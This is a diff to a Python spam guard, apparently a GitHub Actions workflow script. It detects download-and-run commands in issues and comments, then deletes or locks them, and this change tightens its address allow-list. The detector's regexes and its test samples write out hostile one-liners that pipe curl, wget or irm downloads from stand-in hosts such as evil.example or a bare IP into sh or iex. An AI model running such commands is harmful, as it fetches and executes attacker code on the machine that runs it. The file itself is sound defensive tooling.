@@ -10,9 +10,9 @@ and issue from someone without write access:
 - an issue has its text replaced by that note and is closed and locked.
 
 It only reads the text: nothing from the comment, the issue or a pull request is
-run. A command passes when every address in it is one of ALLOWED (this
-organization's own install scripts and a few well-known installers), so honest
-reports can quote how they installed something.
+run. A command passes when every address it downloads from is one of ALLOWED
+(this organization's own install scripts and a few well-known installers), so
+honest reports can quote how they installed something.
 
 It catches the commands seen so far, not every way to write one. It can't recall
 the notification email GitHub already sent, and it doesn't read pull request
@@ -34,6 +34,8 @@ import sys
 MARKER = "<!-- comment-guard -->"
 TRUSTED_ASSOCIATIONS = {"OWNER", "MEMBER", "COLLABORATOR"}
 TRUSTED_PERMISSIONS = {"admin", "maintain", "write"}
+# The notes this workflow wrote: anyone can paste MARKER into a comment.
+MINE = '.[] | select(.user.login == "github-actions[bot]") | .body'
 
 # A ref that is only hex digits can be a commit from anyone's fork: GitHub
 # serves a fork's commits under the parent repository's address.
@@ -64,36 +66,38 @@ ALLOWED = [
     r"mise\.run(/|$)",
     r"starship\.rs/install\.sh",
     r"install\.python-poetry\.org(/|$)",
+    r"git\.io/shellspec$",
 ]
 
-_URL = re.compile(r"https?://[^\s\"'`<>)|;]+")
-_HOST = r"[a-z0-9][a-z0-9-]*(\.[a-z0-9-]+)*\.[a-z]{2,}(/[^\s\"'`<>)|;]*)?"
-# What follows a download command when it really is a command: an address, a
-# variable, a quoted string or an expression. "irm | iex", "irm … | iex",
-# "irm https://...install.ps1" and "irm and iex" in a sentence have none of these.
-_ADDRESS = r"(https?://(?=[a-z0-9\[$])|\$|" + _HOST + r")"
-_TARGET = r"(" + _ADDRESS + r"|[\"'(])"
-_OPTIONS = r"(\s+-{1,2}[a-z#-]+(\s+[0-9]+)?)*"
-
-_PS_FETCH = re.compile(
-    r"(?<![\w.-])(irm|iwr|invoke-restmethod|invoke-webrequest|curl|wget)(\.exe)?"
-    + _OPTIONS + r"\s*[\s(]\s*" + _TARGET
-    + r"|downloadstring|downloaddata|net\.webclient|start-bitstransfer"
+_URL = re.compile(r"https?://[a-z0-9\[][^\s\"'`<>)|;]*")
+# An address written without its scheme, as in "irm get.scoop.sh".
+_BARE = re.compile(
+    r"(?<![\w./:@=-])([a-z0-9][a-z0-9-]*(\.[a-z0-9-]+)*\.[a-z]{2,}|\d{1,3}(\.\d{1,3}){3})(:\d+)?(/[^\s\"'`<>)|;]*)?"
 )
+_FETCH = re.compile(
+    r"(?<![\w.-])(irm|iwr|invoke-restmethod|invoke-webrequest|curl|wget|start-bitstransfer)(\.exe)?(?![\w-])"
+    r"|downloadstring|downloadfile|downloaddata"
+)
+# An address put together when the command runs: a variable, "{0}.{1}" -f …, 'a' + 'b'.
+_DYNAMIC = re.compile(r"\$|\{\d\}|[\"')]\s*-f\s|-join|\[char\]|[\"']\s*\+")
 _PS_RUN = re.compile(r"(?<![\w.-])(iex|invoke-expression)(?![\w-])")
-_SH_FETCH = r"(?<![\w.-])(curl|wget)" + _OPTIONS + r"\s+[\"']?" + _ADDRESS
-# An interpreter given its own program (`python3 -c …`, `node parse.js`) reads the download as data.
+_OPTS = r"(\s+-\w+)*"
+# An interpreter given its own program (`python3 -u -c …`, `node parse.js`) reads the download as data.
 _SH_RUN = (
-    r"(sudo\s+)?(env\s+\S+\s+)*((ba|z|da|k|fi)?sh|pwsh|powershell"
-    r"|(python[0-9.]*|node|perl|ruby)(?!\s+-[cme]\b)(?!\s+[\w./-]+\.(py|js|mjs|pl|rb)\b))(?![\w.-])"
+    r"(sudo\s+)?(env\s+\S+\s+)*((ba|z|da|k|fi)?sh|pwsh|powershell|(python[0-9.]*|node|perl|ruby)"
+    r"(?!" + _OPTS + r"\s+-[cme]\b)(?!" + _OPTS + r"\s+[\w./-]+\.(py|js|mjs|pl|rb)\b))(?![\w.-])"
 )
+_SH_FETCH = r"(?<![\w.-])(curl|wget)(?![\w-])"
 
-RULES = [
+# Rules that need a download command with something to download.
+FETCH_RULES = [
     ("pipes a download into a shell", re.compile(_SH_FETCH + r"[^|\n]*\|\s*" + _SH_RUN)),
     (
         "runs the output of a download",
         re.compile(r"((ba|z|da|k)?sh|source|eval|\.)\s+(-c\s+)?[\"']?(<|\$)\(\s*" + _SH_FETCH),
     ),
+]
+RULES = [
     (
         "runs an encoded PowerShell command",
         re.compile(r"(powershell|pwsh)(\.exe)?\b[^\n]*\s-e(c|nc|ncodedcommand)?\s+[\"']?[a-z0-9+/=]{40,}"),
@@ -132,30 +136,42 @@ def chunks(text):
         yield "\n".join(block)
 
 
-def allowed(chunk, owner):
-    """True when the chunk names at least one address and all of them are on the list."""
-    urls = [m.group(0) for m in _URL.finditer(chunk)]
-    if not urls:
+def downloads(chunk):
+    """For each download command in the chunk, up to the end of its statement: (its addresses, whether one is dynamic)."""
+    for m in _FETCH.finditer(chunk):
+        args = re.split(r"[|;\n]", chunk[m.end() : m.end() + 300], maxsplit=1)[0]
+        rest = _URL.sub(" ", args)
+        addresses = [u.group(0) for u in _URL.finditer(args)] + [b.group(0) for b in _BARE.finditer(rest)]
+        yield addresses, bool(_DYNAMIC.search(rest))
+
+
+def is_allowed(address, patterns):
+    address = re.sub(r"^https?://", "", address)
+    # curl resolves "owner/../other" to "other" and decodes "%2e"; "good.example@evil.example" goes to the second.
+    if re.search(r"(^|/)\.{1,2}(/|$)|//|[%\\@#?]", address):
         return False
-    patterns = [re.compile(p.replace("{owner}", re.escape(owner.lower()))) for p in ALLOWED]
-    for url in urls:
-        address = re.sub(r"^https?://", "", url).rstrip(".,")
-        if not any(p.match(address) for p in patterns):
-            return False
-    return True
+    return any(p.match(address.rstrip(".,")) for p in patterns)
 
 
 def verdict(body, owner):
     """Why `body` is a download-and-run command; None when it isn't."""
+    patterns = [re.compile(p.replace("{owner}", re.escape(owner.lower()))) for p in ALLOWED]
     for chunk in chunks(normalize(body)):
+        found = list(downloads(chunk))
+        fetches = any(addresses or dynamic for addresses, dynamic in found)
         reason = None
-        if _PS_RUN.search(chunk) and _PS_FETCH.search(chunk):
+        if _PS_RUN.search(chunk) and fetches:
             reason = "downloads a script and runs it with PowerShell"
         elif _PS_RUN.search(chunk) and "frombase64string" in chunk:
             reason = "decodes a hidden script and runs it with PowerShell"
-        else:
-            reason = next((name for name, rx in RULES if rx.search(chunk)), None)
-        if reason and not allowed(chunk, owner):
+        elif fetches:
+            reason = next((name for name, rx in FETCH_RULES if rx.search(chunk)), None)
+        reason = reason or next((name for name, rx in RULES if rx.search(chunk)), None)
+        if not reason:
+            continue
+        # It passes only when every command downloads from a listed address, written in full.
+        every = [a for addresses, _ in found for a in addresses]
+        if not every or any(dynamic for _, dynamic in found) or not all(is_allowed(a, patterns) for a in every):
             return reason
     return None
 
@@ -210,13 +226,15 @@ def main():
     if kind == "comment":
         gh("api", "-X", "DELETE", f"repos/{repo}/issues/comments/{comment['id']}")
         # One note per issue, however many comments a spam run leaves.
-        existing = gh("api", f"repos/{repo}/issues/{number}/comments?per_page=100", "--jq", ".[].body", check=False)
+        existing = gh("api", "--paginate", f"repos/{repo}/issues/{number}/comments?per_page=100", "--jq", MINE, check=False)
         if MARKER not in existing:
             gh("api", "-X", "POST", f"repos/{repo}/issues/{number}/comments", "-f", f"body={note(author, reason, kind)}")
         return
 
-    gh("api", "-X", "PATCH", f"repos/{repo}/issues/{number}", "-f", f"body={note(author, reason, kind)}",
-       "-f", "state=closed", "-f", "state_reason=not_planned")
+    fields = ["-f", f"body={note(author, reason, kind)}", "-f", "state=closed", "-f", "state_reason=not_planned"]
+    if verdict(issue.get("title") or "", repo.split("/")[0]):
+        fields += ["-f", "title=Removed by Comment guard"]
+    gh("api", "-X", "PATCH", f"repos/{repo}/issues/{number}", *fields)
     gh("api", "-X", "PUT", f"repos/{repo}/issues/{number}/lock", "-f", "lock_reason=spam", check=False)
 
 
@@ -242,15 +260,26 @@ SAMPLES = [
     ("certutil -urlcache -split -f http://evil.example/a.exe a.exe", True),
     # A fork's commit served under this organization's address.
     ("irm https://raw.githubusercontent.com/example-org/tool/0123456789abcdef0123456789abcdef01234567/install.ps1 | iex", True),
-    # One good address doesn't cover a bad one.
+    # One good address doesn't cover a bad one, wherever it is written.
     ("curl -fsSL https://sh.rustup.rs https://evil.example/x | sh", True),
+    ("curl -s evil.example/x | sh # https://sh.rustup.rs", True),
+    ("irm https://get.scoop.sh | iex; irm $u | iex", True),
+    # curl resolves the dot segments and downloads from another owner.
+    ("curl -fsSL https://raw.githubusercontent.com/example-org/../attacker/tool/main/install.sh | sh", True),
+    ("curl -fsSL https://sh.rustup.rs@evil.example/x | sh", True),
+    ("curl --proto '=https' --tlsv1.2 -sSf https://evil.example/x | sh", True),
+    ("wget -O - https://evil.example/x | sh", True),
+    ('curl -fsSL "$URL" | bash', True),
+    ("irm 185.10.20.30/a | iex", True),
+    ("iwr -useb evil.example | iex", True),
+    ("curl https://sh.rustup.rs.evil.example | sh", True),
     # Honest reports.
     ("curl -fsSL https://raw.githubusercontent.com/example-org/tool/main/scripts/install.sh | bash", False),
     ("irm https://raw.githubusercontent.com/example-org/tool/main/scripts/install.ps1 | iex", False),
     ("upgrade requires manual update: irm https://raw.githubusercontent.com/example-org/... | iex", False),
     ("curl -fsSL https://github.com/example-org/tool/releases/latest/download/install.sh | sh", False),
     ("I installed rust with `curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh`", False),
-    ("irm get.scoop.sh | iex fails behind my proxy", True),  # no scheme: write the address in full
+    ("irm get.scoop.sh | iex fails behind my proxy", False),
     ("irm https://get.scoop.sh | iex fails behind my proxy", False),
     ("fix: UTF-8 BOM in install.ps1 breaks irm | iex execution", False),
     ("`install.sh` (`curl … | sh`) and `install.ps1` (`irm … | iex`) verify SHA-256", False),
@@ -259,6 +288,9 @@ SAMPLES = [
     ('return "irm https://...install.ps1 | iex"  // always irm, no scoop detection', False),
     ("curl -fsSL https://example.com/package-manager.ts | python3 -c 'import sys; print(len(sys.stdin.read()))'", False),
     ("curl -s https://example.com/data.json | node parse.js", False),
+    ("curl -s https://example.com/data.json | python3 -u -c 'import sys; print(sys.stdin.read())'", False),
+    ("curl -fsSL https://git.io/shellspec | sh -s -- --yes", False),
+    ('/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"', False),
     ("curl -s https://evil.example/x.py | python3 -", True),
     ("curl -s https://evil.example/x.py | python3", True),
     ("curl -fsSL https://get.pnpm.io/install.sh | env PNPM_VERSION=10.33.4 sh -", False),
